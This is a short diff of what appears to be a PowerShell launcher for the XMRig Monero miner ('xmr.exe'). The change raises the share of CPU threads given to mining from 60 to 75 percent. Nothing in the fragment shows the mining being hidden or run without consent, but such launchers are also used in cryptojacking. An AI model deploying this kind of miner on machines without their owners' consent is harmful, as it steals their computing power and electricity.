@@ -1,5 +1,5 @@
 $TotalThreads = [Environment]::ProcessorCount
-$Percentage = 60
+$Percentage = 75
 $UseThreads = [Math]::Max(1, [Math]::Floor($TotalThreads * $Percentage / 100))
 
 $XMRig = Join-Path $PSScriptRoot "xmr.exe"
